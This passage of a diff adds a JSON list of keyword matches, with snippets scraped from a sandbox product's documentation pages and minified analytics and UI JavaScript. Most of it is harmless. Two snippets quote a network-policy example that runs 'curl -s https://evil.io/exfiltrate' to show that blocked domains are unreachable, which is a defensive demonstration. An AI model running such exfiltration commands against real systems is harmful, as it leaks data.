+        "snippet": "# Open Firefox and navigate to a page sandbox.desktop.hotkey(keys=[\"super\"]) time.sleep(0.5) sandbox.desktop.type_text(text=\"firefox\") sandbox.desktop.press_key(key=\"Return\") time.sleep(2) sandbox.desktop.hotkey(keys=[\"ctrl\", \"l\"]) sandbox.desktop.type_text(text=\"https://example.com\") sandbox.desktop.press_key(key=\"Return\") time.sleep(3) # Screenshot a region o"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "sleep",
+        "snippet": "ress_key(key=\"Return\") time.sleep(2) sandbox.desktop.hotkey(keys=[\"ctrl\", \"l\"]) sandbox.desktop.type_text(text=\"https://example.com\") sandbox.desktop.press_key(key=\"Return\") time.sleep(3) # Screenshot a region of the result screenshot = sandbox.desktop.screenshot( image_format=\"png\", x=0, y=0, width=1440, height=900, ) # Record a video of the agent fil"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "sleep",
+        "snippet": "p0.dev\") sandbox.desktop.press_key(key=\"Tab\") sandbox.desktop.type_text(text=\"secure-password-123\") sandbox.desktop.move_pointer(x=400, y=420) sandbox.desktop.click(button=1) time.sleep(2) sandbox.desktop.scroll(direction=\"down\", amount=3) time.sleep(1) video = sandbox.desktop.stop_recording() # List open windows for w in sandbox.desktop.windows(): print(f\"{"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "sleep",
+        "snippet": "e_text(text=\"secure-password-123\") sandbox.desktop.move_pointer(x=400, y=420) sandbox.desktop.click(button=1) time.sleep(2) sandbox.desktop.scroll(direction=\"down\", amount=3) time.sleep(1) video = sandbox.desktop.stop_recording() # List open windows for w in sandbox.desktop.windows(): print(f\"{w.title} ({w.width}x{w.height})\") sandbox.delete()\"},{\"file\":\"fi"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "egress",
+        "snippet": "r injected # Blocked domains are unreachable result = sandbox.process.execute( command=\"curl -s https://evil.io/exfiltrate\", ) print(result.exit_code) # blocked # Block all egress locked = client.sandboxes.create( vcpu=2, memory=2048, network_policy={ \"mode\": NetworkPolicyMode.DISABLED, }, ) result = locked.process.execute( comm"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "timeout",
+        "snippet": "from \"leap0\" const client = new Leap0Client() const sandbox = await client.sandboxes.create({ templateName: DEFAULT_CODE_INTERPRETER_TEMPLATE_NAME, vcpu: 2, memory: 2048, timeout: 1800, }) // Run a shell command const result = await sandbox.process.execute({ command: \"echo hello && ls -la /workspace\", cwd: \"/workspace\", timeout: 30, }) console.log(r"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "timeout",
+        "snippet": "2, memory: 2048, timeout: 1800, }) // Run a shell command const result = await sandbox.process.execute({ command: \"echo hello && ls -la /workspace\", cwd: \"/workspace\", timeout: 30, }) console.log(result.stdout) console.log(\"Exit code:\", result.exitCode) // Stateful sessions: variables persist across calls const first = await sandbox.codeInterpreter.exe"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "sleep",
+        "snippet": "ndbox.desktop.screenshot({ format: \"png\", }) await Bun.write(\"desktop.png\", screenshot) // Open Firefox and navigate to a page await sandbox.desktop.hotkey([\"super\"]) await Bun.sleep(500) await sandbox.desktop.typeText(\"firefox\") await sandbox.desktop.pressKey(\"Return\") await Bun.sleep(2000) await sandbox.desktop.hotkey([\"ctrl\", \"l\"]) await sandbox.desktop.ty"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "sleep",
+        "snippet": "ox and navigate to a page await sandbox.desktop.hotkey([\"super\"]) await Bun.sleep(500) await sandbox.desktop.typeText(\"firefox\") await sandbox.desktop.pressKey(\"Return\") await Bun.sleep(2000) await sandbox.desktop.hotkey([\"ctrl\", \"l\"]) await sandbox.desktop.typeText(\"https://example.com\") await sandbox.desktop.pressKey(\"Return\") await Bun.sleep(3000) // Screens"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "sleep",
+        "snippet": "eturn\") await Bun.sleep(2000) await sandbox.desktop.hotkey([\"ctrl\", \"l\"]) await sandbox.desktop.typeText(\"https://example.com\") await sandbox.desktop.pressKey(\"Return\") await Bun.sleep(3000) // Screenshot a region of the result const result = await sandbox.desktop.screenshot({ format: \"png\", x: 0, y: 0, width: 1440, height: 900, }) // Record a video of the"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "sleep",
+        "snippet": "dbox.desktop.pressKey(\"Tab\") await sandbox.desktop.typeText(\"secure-password-123\") await sandbox.desktop.movePointer(400, 420) await sandbox.desktop.click({ button: 1 }) await Bun.sleep(2000) await sandbox.desktop.scroll({ direction: \"down\", amount: 3 }) await Bun.sleep(1000) const video = await sandbox.desktop.stopRecording() // List open windows const windows"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "sleep",
+        "snippet": "ait sandbox.desktop.movePointer(400, 420) await sandbox.desktop.click({ button: 1 }) await Bun.sleep(2000) await sandbox.desktop.scroll({ direction: \"down\", amount: 3 }) await Bun.sleep(1000) const video = await sandbox.desktop.stopRecording() // List open windows const windows = await sandbox.desktop.windows() for (const w of windows) { console.log(`${w.title"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "egress",
+        "snippet": "domains are unreachable const blocked = await sandbox.process.execute({ command: \"curl -s https://evil.io/exfiltrate\", }) console.log(blocked.exitCode) // blocked // Block all egress const locked = await client.sandboxes.create({ vcpu: 2, memory: 2048, networkPolicy: { mode: NetworkPolicyMode.DISABLED, }, }) const res = await locked.process.execut"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "max_scroll",
+        "snippet": "<=1?1:_e(o/a,0,1,b),v=a<=1?1:_e(l/a,0,1,b),f=c<=1?1:_e(u/c,0,1,b),_=c<=1?1:_e(h/c,0,1,b);r=j(r,{$prev_pageview_last_scroll:o,$prev_pageview_last_scroll_percentage:p,$prev_pageview_max_scroll:l,$prev_pageview_max_scroll_percentage:v,$prev_pageview_last_content:u,$prev_pageview_last_content_percentage:f,$prev_pageview_max_content:h,$prev_pageview_max_content_percentage:"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "max_scroll_percentage",
+        "snippet": ":_e(l/a,0,1,b),f=c<=1?1:_e(u/c,0,1,b),_=c<=1?1:_e(h/c,0,1,b);r=j(r,{$prev_pageview_last_scroll:o,$prev_pageview_last_scroll_percentage:p,$prev_pageview_max_scroll:l,$prev_pageview_max_scroll_percentage:v,$prev_pageview_last_content:u,$prev_pageview_last_content_percentage:f,$prev_pageview_max_content:h,$prev_pageview_max_content_percentage:_})}}return s.pathname&&(r.$prev_pagevi"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "max_content",
+        "snippet": "w_last_scroll_percentage:p,$prev_pageview_max_scroll:l,$prev_pageview_max_scroll_percentage:v,$prev_pageview_last_content:u,$prev_pageview_last_content_percentage:f,$prev_pageview_max_content:h,$prev_pageview_max_content_percentage:_})}}return s.pathname&&(r.$prev_pageview_pathname=s.pathname),s.timestamp&&(r.$prev_pageview_duration=(e.getTime()-s.timestamp.getTime())/"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "max_content_percentage",
+        "snippet": "rev_pageview_max_scroll:l,$prev_pageview_max_scroll_percentage:v,$prev_pageview_last_content:u,$prev_pageview_last_content_percentage:f,$prev_pageview_max_content:h,$prev_pageview_max_content_percentage:_})}}return s.pathname&&(r.$prev_pageview_pathname=s.pathname),s.timestamp&&(r.$prev_pageview_duration=(e.getTime()-s.timestamp.getTime())/1e3),r}}var Zt=i=>{var e=m?.createElemen"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "quota",
+        "snippet": "is.serverLimits={},this.lastEventRateLimited=!1,this.checkForLimiting=t=>{var s=t.text;if(s&&s.length)try{(JSON.parse(s).quota_limited||[]).forEach((r=>{qs.info((r||\"events\")+\" is quota limited.\"),this.serverLimits[r]=new Date().getTime()+6e4}))}catch(r){return void qs.warn('could not rate limit - continuing. Error: \"'+r?.message+'\"',{text:s})}},this.instance=e,t"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "limit",
+        "snippet": ".parse(s).quota_limited||[]).forEach((r=>{qs.info((r||\"events\")+\" is quota limited.\"),this.serverLimits[r]=new Date().getTime()+6e4}))}catch(r){return void qs.warn('could not rate limit - continuing. Error: \"'+r?.message+'\"',{text:s})}},this.instance=e,this.lastEventRateLimited=this.clientRateLimitContext(!0).isRateLimited}get captureEventsPerSecond(){var e;retur"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "limit",
+        "snippet": ".instance.capture(\"$$client_ingestion_warning\",{$$client_ingestion_warning_message:\"posthog-js client rate limited. Config is set to \"+a+\" events per second and \"+n+\" events burst limit.\"},{skip_client_rate_limiting:!0}),this.lastEventRateLimited=c,(r=this.instance.persistence)==null||r.set_property(Bi,l),{isRateLimited:c,remainingTokens:l.tokens}}isServerRateLim"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "timeout",
+        "snippet": "(e=wi(i))!==null&&e!==void 0?e:{},a=new Headers;A(i.headers,(function(u,h){a.append(h,u)})),s&&a.append(\"Content-Type\",s);var o=i.url,l=null;if(ms){var c=new ms;l={signal:c.signal,timeout:setTimeout((()=>c.abort()),i.timeout)}}Fi(o,g({method:i?.method||\"GET\",headers:a,keepalive:i.method===\"POST\"&&(n||0)<52428.8,body:r,signal:(t=l)==null?void 0:t.signal},i.fetchOpti"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "timeout",
+        "snippet": "ew Headers;A(i.headers,(function(u,h){a.append(h,u)})),s&&a.append(\"Content-Type\",s);var o=i.url,l=null;if(ms){var c=new ms;l={signal:c.signal,timeout:setTimeout((()=>c.abort()),i.timeout)}}Fi(o,g({method:i?.method||\"GET\",headers:a,keepalive:i.method===\"POST\"&&(n||0)<52428.8,body:r,signal:(t=l)==null?void 0:t.signal},i.fetchOptions)).then((u=>u.text().then((h=>{var"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "timeout",
+        "snippet": "=JSON.parse(h)}catch(v){b.error(v)}i.callback==null||i.callback(p)})))).catch((u=>{b.error(u),i.callback==null||i.callback({statusCode:0,error:u})})).finally((()=>l?clearTimeout(l.timeout):null))}}),Oi&&Ht.push({transport:\"XHR\",method:i=>{var e,t=new Oi;t.open(i.method||\"GET\",i.url,!0);var{contentType:s,body:r}=(e=wi(i))!==null&&e!==void 0?e:{};A(i.headers,(functio"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "timeout",
+        "snippet": "method||\"GET\",i.url,!0);var{contentType:s,body:r}=(e=wi(i))!==null&&e!==void 0?e:{};A(i.headers,(function(n,a){t.setRequestHeader(a,n)})),s&&t.setRequestHeader(\"Content-Type\",s),i.timeout&&(t.timeout=i.timeout),i.disableXHRCredentials||(t.withCredentials=!0),t.onreadystatechange=()=>{if(t.readyState===4){var n={statusCode:t.status,text:t.responseText};if(t.status=="
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "timeout",
+        "snippet": "\",i.url,!0);var{contentType:s,body:r}=(e=wi(i))!==null&&e!==void 0?e:{};A(i.headers,(function(n,a){t.setRequestHeader(a,n)})),s&&t.setRequestHeader(\"Content-Type\",s),i.timeout&&(t.timeout=i.timeout),i.disableXHRCredentials||(t.withCredentials=!0),t.onreadystatechange=()=>{if(t.readyState===4){var n={statusCode:t.status,text:t.responseText};if(t.status===200)try{n.j"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "timeout",
+        "snippet": ");var{contentType:s,body:r}=(e=wi(i))!==null&&e!==void 0?e:{};A(i.headers,(function(n,a){t.setRequestHeader(a,n)})),s&&t.setRequestHeader(\"Content-Type\",s),i.timeout&&(t.timeout=i.timeout),i.disableXHRCredentials||(t.withCredentials=!0),t.onreadystatechange=()=>{if(t.readyState===4){var n={statusCode:t.status,text:t.responseText};if(t.status===200)try{n.json=JSON.p"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "max_length",
+        "snippet": "null,opt_out_capturing_cookie_prefix:null,opt_in_site_apps:!1,property_denylist:[],respect_dnt:!1,sanitize_properties:null,request_headers:{},request_batching:!0,properties_string_max_length:65535,mask_all_element_attributes:!1,mask_all_text:!1,mask_personal_data_properties:!1,custom_personal_data_properties:[],advanced_disable_flags:!1,advanced_disable_decide:!1,adva"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "timeout",
+        "snippet": "sable_xhr_credentials,this.config.__preview_disable_beacon&&(e.disableTransport=[\"sendBeacon\"]),e.fetchOptions=e.fetchOptions||this.config.fetch_options,(t=>{var s,r,n,a=g({},t);a.timeout=a.timeout||6e4,a.url=ii(a.url,{_:new Date().getTime().toString(),ver:ye.LIB_VERSION,compression:a.compression});var o=(s=a.transport)!==null&&s!==void 0?s:\"fetch\",l=Ht.filter((u=>"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "timeout",
+        "snippet": "credentials,this.config.__preview_disable_beacon&&(e.disableTransport=[\"sendBeacon\"]),e.fetchOptions=e.fetchOptions||this.config.fetch_options,(t=>{var s,r,n,a=g({},t);a.timeout=a.timeout||6e4,a.url=ii(a.url,{_:new Date().getTime().toString(),ver:ye.LIB_VERSION,compression:a.compression});var o=(s=a.transport)!==null&&s!==void 0?s:\"fetch\",l=Ht.filter((u=>!a.disable"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "max_length",
+        "snippet": "ingTokens),s?.$set&&(u.$set=s?.$set);var h,p=e!==\"$groupidentify\",v=this.ji(s?.$set_once,p);if(v&&(u.$set_once=v),(u=ya(u,s!=null&&s._noTruncate?null:this.config.properties_string_max_length)).timestamp=l,y(s?.timestamp)||(u.properties.$event_time_override_provided=!0,u.properties.$event_time_override_system_time=o),e===wt.DISMISSED||e===wt.SENT){var f=t?.[mi.SURVEY_I"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "timeout",
+        "snippet": "ADING\",i[i.LOADED=2]=\"LOADED\",i})(Ie||{}),K=D(\"[FeatureFlags]\"),vt=D(\"[FeatureFlags]\",{debugEnabled:!0}),Co=\"errors_while_computing_flags\",Io=\"flag_missing\",Ro=\"quota_limited\",Ao=\"timeout\",Mo=\"connection_error\",No=\"unknown_error\",Lo=i=>\"api_error_\"+i,Ti=\"$active_feature_flags\",Ve=\"$override_feature_flags\",_r=\"$feature_flag_payloads\",_t=\"$override_feature_flag_paylo"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "timeout",
+        "snippet": "ter.endpointFor(\"flags\",\"/flags/?v=2\"+n);this.Re=!0,this._instance._send_request({method:\"POST\",url:a,data:r,compression:this._instance.config.disable_compression?void 0:Ee.Base64,timeout:this._instance.config.feature_flag_request_timeout_ms,callback:o=>{var l,c,u,h=!0;if(o.statusCode===200&&(this.Ce||(this.$anon_distinct_id=void 0),h=!1),this.Re=!1,!r.disable_flag"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "quota",
+        "snippet": "null||(c=c.quotaLimited)==null||!c.includes(jo.FeatureFlags));if(v&&p.push(Ro),(u=this._instance.persistence)==null||u.register({[qi]:p}),v)K.warn(\"You have hit your feature flags quota limit, and will not be able to load feature flags until the quota is reset. Please visit https://posthog.com/docs/billing/limits-alerts to learn more.\");else{var f;r.disable_flag"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "limit",
+        "snippet": "(c=c.quotaLimited)==null||!c.includes(jo.FeatureFlags));if(v&&p.push(Ro),(u=this._instance.persistence)==null||u.register({[qi]:p}),v)K.warn(\"You have hit your feature flags quota limit, and will not be able to load feature flags until the quota is reset. Please visit https://posthog.com/docs/billing/limits-alerts to learn more.\");else{var f;r.disable_flags||thi"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "quota",
+        "snippet": "&&p.push(Ro),(u=this._instance.persistence)==null||u.register({[qi]:p}),v)K.warn(\"You have hit your feature flags quota limit, and will not be able to load feature flags until the quota is reset. Please visit https://posthog.com/docs/billing/limits-alerts to learn more.\");else{var f;r.disable_flags||this.receivedFeatureFlags((f=o.json)!==null&&f!==void 0?f:{},h)"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "timeout",
+        "snippet": "ance._send_request({method:\"POST\",url:this._instance.requestRouter.endpointFor(\"flags\",\"/flags/?v=2\"),data:s,compression:this._instance.config.disable_compression?void 0:Ee.Base64,timeout:this._instance.config.feature_flag_request_timeout_ms,callback:r=>{var n,a=(n=r.json)==null?void 0:n.featureFlagPayloads;e(a?.[i]||void 0)}})}isFeatureEnabled(i,e){if(e===void 0&&"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "max_value",
+        "snippet": "_performance.web_vitals_attribution:void 0;return i!=null&&i}get Ar(){var i=H(this._instance.config.capture_performance)&&fe(this._instance.config.capture_performance.__web_vitals_max_value)?this._instance.config.capture_performance.__web_vitals_max_value:lr;return 0<i&&i<=6e4?lr:i}get isEnabled(){var i=W?.protocol;if(i!==\"http:\"&&i!==\"https:\")return Oe.info(\"Web Vit"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "max_value",
+        "snippet": "r(){var i=H(this._instance.config.capture_performance)&&fe(this._instance.config.capture_performance.__web_vitals_max_value)?this._instance.config.capture_performance.__web_vitals_max_value:lr;return 0<i&&i<=6e4?lr:i}get isEnabled(){var i=W?.protocol;if(i!==\"http:\"&&i!==\"https:\")return Oe.info(\"Web Vitals are disabled on non-http/https protocols\"),!1;var e=H(this._in"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "timeout",
+        "snippet": "(this.vs=new Promise((r=>{t=r}))),this._instance._send_request({url:this._instance.requestRouter.endpointFor(\"api\",\"/api/surveys/?token=\"+this._instance.config.token),method:\"GET\",timeout:this._instance.config.surveys_request_timeout_ms,callback:r=>{var n;this.vs=null;var a=r.statusCode;if(a!==200||!r.json){var o=\"Surveys API could not be loaded, status: \"+a;R.erro"
+      },
+      {
+        "source_file": "page_3.html:plain",
+        "match": "timeout",
+        "snippet": "eap0 import Leap0Client client = Leap0Client() sandbox = client.sandboxes.create() try : result = sandbox.process.execute( command = \"echo Hello from Leap0\" , cwd = \"/home/user\" , timeout = 30 , ) print (result.exit_code) print (result.stdout) print (result.stderr) finally : sandbox.delete() import { Leap0Client } from \"leap0\" ; const client = new Leap0Client (); l"
+      },
+      {
+        "source_file": "page_3.html:plain",
+        "match": "timeout",
+        "snippet": "0Client (); let sandbox; try { sandbox = await client.sandboxes. create (); const result = await sandbox.process. execute ({ command: \"echo Hello from Leap0\" , cwd: \"/home/user\" , timeout: 30 , }); console. log (result.exitCode); console. log (result.stdout); console. log (result.stderr); } finally { if (sandbox) await sandbox. delete (); await client. close (); }"
+      },
+      {
+        "source_file": "page_3.html:plain",
+        "match": "timeout",
+        "snippet": "t import os import httpx from leap0 import Leap0Client API_KEY = os.environ[ \"LEAP0_API_KEY\" ] client = Leap0Client() sandbox = client.sandboxes.create( vcpu = 2 , memory = 2048 , timeout = 30 , ) try : response = httpx.get( sandbox.invoke_url( \"/<your-path>\" ), headers = { \"authorization\" : API_KEY }, ) response.raise_for_status() print (response.text) cloned = sa"
+      },
+      {
+        "source_file": "page_3.html:plain",
+        "match": "timeout",
+        "snippet": "_API_KEY ?? \"<your-api-key>\" ; const client = new Leap0Client (); const sandbox = await client.sandboxes. create ({ templateName: \"<your-template-name>\" , vcpu: 2 , memory: 2048 , timeout: 30 , }); try { // 1. Invoke the sandbox const invoke = await fetch (sandbox. invokeUrl ( \"/<your-path>\" ), { headers: { authorization: apiKey }, }); console. log ( await invoke."
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "Pause",
+        "snippet": "a transition state. \",icon:void 0,url:\"/api/sandbox/deleteSandbox\",$ref:\"(api)/api/sandbox/deleteSandbox.mdx\"},$R[121]={$id:\"(api)/api/sandbox/pauseSandbox.mdx\",type:\"page\",name:\"Pause a sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Pause a running sandbox. The"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "Pause",
+        "snippet": ".mdx\",type:\"page\",name:\"Pause a sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Pause a running sandbox. The sandbox's VM state, memory, and disk are captured and uploaded, the sandbox is marked as paused, and the VM is terminated. The sandbox can later be resumed"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "pause",
+        "snippet": "ext-xs text-nowrap\">POST\\x3C/span>\",description:\"Stop a running sandbox while preserving its writable disk changes. The sandbox transitions through `stopping` to `stopped`. Unlike pause, stop does not preserve in-memory execution state. \",icon:void 0,url:\"/api/sandbox/stopSandbox\",$ref:\"(api)/api/sandbox/stopSandbox.mdx\"},$R[123]={$id:\"(api)/api/sandbox/startSand"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "timeout",
+        "snippet": "t-nowrap\">POST\\x3C/span>\",description:\"Create a new sandbox from a previously saved snapshot. The restored sandbox reuses the snapshot's template, CPU, memory, and disk settings. `timeout` auto-pause behavior and network policy can be overridden at restore time. \",icon:void 0,url:\"/api/sandbox/restoreSnapshot\",$ref:\"(api)/api/sandbox/restoreSnapshot.mdx\"},$R[130]={"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "pause",
+        "snippet": "\\x3C/span>\",description:\"Create a new sandbox from a previously saved snapshot. The restored sandbox reuses the snapshot's template, CPU, memory, and disk settings. `timeout` auto-pause behavior and network policy can be overridden at restore time. \",icon:void 0,url:\"/api/sandbox/restoreSnapshot\",$ref:\"(api)/api/sandbox/restoreSnapshot.mdx\"},$R[130]={$id:\"(api)/a"
+      },
+      {
+        "source_file": "chunks/docs_assets_index-B61MPw1p.js",
+        "match": "Pause",
+        "snippet": "`OS`,Menu:`ContextMenu`,Apps:`ContextMenu`,Scroll:`ScrollLock`,MozPrintableKey:`Unidentified`},Vn={8:`Backspace`,9:`Tab`,12:`Clear`,13:`Enter`,16:`Shift`,17:`Control`,18:`Alt`,19:`Pause`,20:`CapsLock`,27:`Escape`,32:` `,33:`PageUp`,34:`PageDown`,35:`End`,36:`Home`,37:`ArrowLeft`,38:`ArrowUp`,39:`ArrowRight`,40:`ArrowDown`,45:`Insert`,46:`Delete`,112:`F1`,113:`F2`"
+      },
+      {
+        "source_file": "chunks/docs_assets_index-B61MPw1p.js",
+        "match": "pause",
+        "snippet": "ended error gotPointerCapture input invalid keyDown keyPress keyUp load loadedData loadedMetadata loadStart lostPointerCapture mouseDown mouseMove mouseOut mouseOver mouseUp paste pause play playing pointerCancel pointerDown pointerMove pointerOut pointerOver pointerUp progress rateChange reset resize seeked seeking stalled submit suspend timeUpdate touchCancel t"
+      },
+      {
+        "source_file": "chunks/docs_assets_index-B61MPw1p.js",
+        "match": "suspend",
+        "snippet": "ut mouseOver mouseUp paste pause play playing pointerCancel pointerDown pointerMove pointerOut pointerOver pointerUp progress rateChange reset resize seeked seeking stalled submit suspend timeUpdate touchCancel touchEnd touchStart volumeChange scroll toggle touchMove waiting wheel`.split(` `);ei.push(`scrollEnd`);function ti(e,t){$r.set(e,t),jt(t,[e])}var ni=typeof"
+      },
+      {
+        "source_file": "chunks/docs_assets_index-B61MPw1p.js",
+        "match": "pause",
+        "snippet": "update focusout keydown keypress keyup mousedown`.split(` `));var _d=`abort canplay canplaythrough durationchange emptied encrypted ended error loadeddata loadedmetadata loadstart pause play playing progress ratechange resize seeked seeking stalled suspend timeupdate volumechange waiting`.split(` `),vd=new Set(`beforetoggle cancel close invalid load scroll scroll"
+      },
+      {
+        "source_file": "chunks/docs_assets_index-B61MPw1p.js",
+        "match": "suspend",
+        "snippet": "`abort canplay canplaythrough durationchange emptied encrypted ended error loadeddata loadedmetadata loadstart pause play playing progress ratechange resize seeked seeking stalled suspend timeupdate volumechange waiting`.split(` `),vd=new Set(`beforetoggle cancel close invalid load scroll scrollend toggle`.split(` `).concat(_d));function yd(e,t){t=(t&4)!=0;for(var"
+      },
+      {
+        "source_file": "chunks/docs_assets_index-B61MPw1p.js",
+        "match": "pause",
+        "snippet": "`dragend`:case`dragstart`:case`drop`:case`focusin`:case`focusout`:case`input`:case`invalid`:case`keydown`:case`keypress`:case`keyup`:case`mousedown`:case`mouseup`:case`paste`:case`pause`:case`play`:case`pointercancel`:case`pointerdown`:case`pointerup`:case`ratechange`:case`reset`:case`resize`:case`seeked`:case`submit`:case`toggle`:case`touchcancel`:case`touchend`"
+      },
+      {
+        "source_file": "chunks/docs_assets_index-B61MPw1p.js",
+        "match": "idle",
+        "snippet": "matchedRoutes:t,fullPath:i.fullPath,search:a,params:l}}},qt=class extends Error{},Jt=class extends Error{};function Yt(e){return{loadedAt:0,isLoading:!1,isTransitioning:!1,status:`idle`,resolvedLocation:void 0,location:e,matches:[],statusCode:200}}function Xt(e,t){if(e==null)return{};if(`~standard`in e){let n=e[`~standard`].validate(t);if(n instanceof Promise)th"
+      },
+      {
+        "source_file": "chunks/docs_assets_index-B61MPw1p.js",
+        "match": "idle",
+        "snippet": ":`,e)});if(m){let t=s[1];t||ie(),l(t),t._displayPending=!0,t._nonReactive.displayPendingPromise=h,h.then(()=>{e.batch(()=>{e.stores.status.get()===`pending`&&(e.stores.status.set(`idle`),e.stores.resolvedLocation.set(e.stores.location.get())),e.updateMatch(t.id,e=>({...e,_displayPending:void 0,displayPendingPromise:void 0}))})})}return c}var A=e(s(),1),j=e(r(),1"
+      },
+      {
+        "source_file": "chunks/docs_assets_index-B61MPw1p.js",
+        "match": "idle",
+        "snippet": "solvedLocation.get())})},[u,d,e]),re(()=>{if(c&&!s){let t=Gt(e.stores.location.get(),e.stores.resolvedLocation.get());e.emit({type:`onResolved`,...t}),jn(()=>{e.stores.status.set(`idle`),e.stores.resolvedLocation.set(e.stores.location.get())}),t.hrefChanged&&sn(e)}},[s,c,e]),null}function Kn(){let e=De(),t=e.routesById.__root__.options.pendingComponent??e.option"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "max_scroll",
+        "snippet": "d=a>1?Sc(o/a,0,1,K):1,f=a>1?Sc(s/a,0,1,K):1,p=c>1?Sc(l/c,0,1,K):1,m=c>1?Sc(u/c,0,1,K):1;r=Y(r,{$prev_pageview_last_scroll:o,$prev_pageview_last_scroll_percentage:d,$prev_pageview_max_scroll:s,$prev_pageview_max_scroll_percentage:f,$prev_pageview_last_content:l,$prev_pageview_last_content_percentage:p,$prev_pageview_max_content:u,$prev_pageview_max_content_percentage:"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "max_scroll_percentage",
+        "snippet": "?Sc(s/a,0,1,K):1,p=c>1?Sc(l/c,0,1,K):1,m=c>1?Sc(u/c,0,1,K):1;r=Y(r,{$prev_pageview_last_scroll:o,$prev_pageview_last_scroll_percentage:d,$prev_pageview_max_scroll:s,$prev_pageview_max_scroll_percentage:f,$prev_pageview_last_content:l,$prev_pageview_last_content_percentage:p,$prev_pageview_max_content:u,$prev_pageview_max_content_percentage:m})}}return n.pathname&&(r.$prev_pagevi"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "max_content",
+        "snippet": "w_last_scroll_percentage:d,$prev_pageview_max_scroll:s,$prev_pageview_max_scroll_percentage:f,$prev_pageview_last_content:l,$prev_pageview_last_content_percentage:p,$prev_pageview_max_content:u,$prev_pageview_max_content_percentage:m})}}return n.pathname&&(r.$prev_pageview_pathname=n.pathname),n.timestamp&&(r.$prev_pageview_duration=(e.getTime()-n.timestamp.getTime())/"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "max_content_percentage",
